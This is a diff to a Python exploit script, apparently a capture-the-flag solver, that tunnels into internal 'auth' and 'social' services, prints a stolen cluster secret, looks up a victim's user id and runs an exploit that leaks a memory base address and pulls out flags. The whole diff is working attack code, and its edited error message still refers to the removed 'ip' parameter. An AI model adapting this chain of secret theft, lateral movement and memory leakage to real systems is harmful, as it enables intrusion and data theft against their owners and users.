@@ -49,9 +49,9 @@ def _new_user(prefix):
     return s, u, r.json()["user_id"], s.cookies.get("session")
 
 
-def _connect(t, ip, port):
+def _connect(t, name, port):
     t.settimeout(8)
-    t.sendall(socket.inet_aton(ip) + struct.pack("!H", port))
+    t.sendall(R.name_handshake(name, port))
     st = _recvn(t, 1)
     if st != b"\x00":
         raise RuntimeError("tunnel connect to %s:%d failed: %r" % (ip, port, st))
@@ -91,12 +91,12 @@ def main():
     print("[*] stolen cluster_secret:", secret.decode(errors="replace"))
 
     if target_uid is None:
-        _connect(t, R.service_ip(4, "auth"), 9001)
+        _connect(t, "auth", 9001)
         target_uid = _auth_lookup(t, secret, target_user)
         print("[*] resolved victim uid=%d via AUTH over the tunnel" % target_uid)
         _close_target(t)
 
-    _connect(t, R.service_ip(4, "social"), 9002)
+    _connect(t, "social", 9002)
     base, blob = soc.exploit(t, secret, auid, atok, target_uid, exfil_fds=range(3, 17))
     print("[*] SOCIAL base:", hex(base))
     flags = [f.decode() for f in soc.FLAG_RE.findall(blob)]
